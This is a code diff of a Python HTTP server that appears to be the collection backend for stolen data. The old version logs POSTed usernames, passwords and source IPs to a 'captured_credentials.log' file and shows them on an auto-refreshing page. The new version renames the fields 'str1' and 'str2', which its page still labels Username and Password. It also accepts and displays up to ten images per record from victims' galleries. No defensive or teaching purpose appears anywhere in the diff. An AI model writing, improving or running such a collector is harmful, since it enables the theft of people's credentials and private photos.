@@ -1,68 +1,79 @@
-import html
 import json
-from datetime import datetime, timezone
+from html import escape
 from http.server import BaseHTTPRequestHandler, HTTPServer
-from pathlib import Path
+from string import Template
 
-LOG_FILE = Path(__file__).resolve().parent / "captured_credentials.log"
-FIELDS = ("timestamp", "username", "password", "source_ip")
+MAX_IMAGES = 10
+captures = []
 
-
-def captures():
-    if not LOG_FILE.exists():
-        return []
-    return [json.loads(l) for l in LOG_FILE.read_text().splitlines() if l.strip()]
-
+PAGE = """<!doctype html>
+<meta charset="utf-8">
+<title>Captures</title>
+<style>
+  body { font-family: sans-serif; margin: 20px; }
+  table { border-collapse: collapse; width: 100%; }
+  th, td { border: 1px solid #ccc; padding: 8px; vertical-align: top; text-align: left; }
+  img { max-width: 150px; max-height: 150px; margin: 2px; }
+</style>
+<h1>Captures ($count)</h1>
+<table>
+  <tr><th>Username</th><th>Password</th><th>10 last saved images in gallery</th></tr>
+  $rows
+</table>
+"""
 
 def render_page():
-    rows = list(reversed(captures()))
-    trs = "".join(
-        "<tr>" + "".join(f"<td>{html.escape(str(c.get(k, '')))}</td>" for k in FIELDS) + "</tr>"
-        for c in rows
-    )
-    return (
-        "<!doctype html><meta charset=utf-8><meta http-equiv=refresh content=2>"
-        "<title>Captures</title>"
-        "<style>table{border-collapse:collapse}td,th{border:1px solid #ccc;padding:6px 10px}</style>"
-        f"<h2>Captured credentials ({len(rows)})</h2>"
-        f"<table><tr><th>Date</th><th>User</th><th>Password</th><th>IP</th></tr>{trs}</table>"
-    ).encode()
+    rows = ""
+    for c in reversed(captures):
+        images = "".join(
+            f'<img src="data:{escape(i["mime"])};base64,{escape(i["data"])}" alt="{escape(i["name"])}">'
+            for i in c["images"]
+        )
+        rows += f"<tr><td>{escape(c['str1'])}</td><td>{escape(c['str2'])}</td><td>{images}</td></tr>\n"
+    return Template(PAGE).substitute(count=len(captures), rows=rows)
 
 
-class CaptureHandler(BaseHTTPRequestHandler):
-    def _reply(self, body, content_type="application/json"):
-        self.send_response(200)
-        self.send_header("Content-Type", content_type)
+class Handler(BaseHTTPRequestHandler):
+    def reply(self, code, text, content_type="text/plain"):
+        body = text.encode("utf-8")
+        self.send_response(code)
+        self.send_header("Content-Type", content_type + "; charset=utf-8")
         self.send_header("Content-Length", str(len(body)))
         self.end_headers()
         self.wfile.write(body)
 
-    def do_POST(self):
-        length = int(self.headers.get("Content-Length", 0))
-        data = json.loads(self.rfile.read(length) or b"{}")
-        record = {
-            "timestamp": datetime.now(timezone.utc).isoformat(),
-            "username": data.get("username", ""),
-            "password": data.get("password", ""),
-            "source_ip": self.client_address[0],
-        }
-        print(f"[CAPTURED] {record}")
-        with LOG_FILE.open("a", encoding="utf-8") as f:
-            f.write(json.dumps(record) + "\n")
-        self._reply(b'{"status": "ok"}')
-
     def do_GET(self):
         if self.path == "/":
-            self._reply(render_page(), "text/html; charset=utf-8")
+            self.reply(200, render_page(), "text/html")
         else:
-            self._reply(b'{"status": "alive"}')
+            self.reply(404, "Not found")
 
-    def log_message(self, *args):
-        pass
+    def do_POST(self):
+        if self.path != "/capture":
+            return self.reply(404, "Not found")
+
+        try:
+            length = int(self.headers["Content-Length"])
+            data = json.loads(self.rfile.read(length))
+            capture = {
+                "str1": str(data["str1"]),
+                "str2": str(data["str2"]),
+                "images": [
+                    {key: str(image[key]) for key in ("name", "mime", "data")}
+                    for image in data.get("images", [])
+                ],
+            }
+        except (KeyError, TypeError, ValueError):
+            return self.reply(400, "Invalid JSON")
+
+        if len(capture["images"]) > MAX_IMAGES:
+            return self.reply(400, f"Too many images (max {MAX_IMAGES})")
+
+        captures.append(capture)
+        self.reply(200, "OK")
 
 
 if __name__ == "__main__":
-    port = 8080
-    print(f"Web UI: http://127.0.0.1:{port}/")
-    print(f"Log file: {LOG_FILE}")
-    HTTPServer(("0.0.0.0", port), CaptureHandler).serve_forever()
+    print("Listening on http://127.0.0.1:8080")
+    HTTPServer(("127.0.0.1", 8080), Handler).serve_forever()
+    
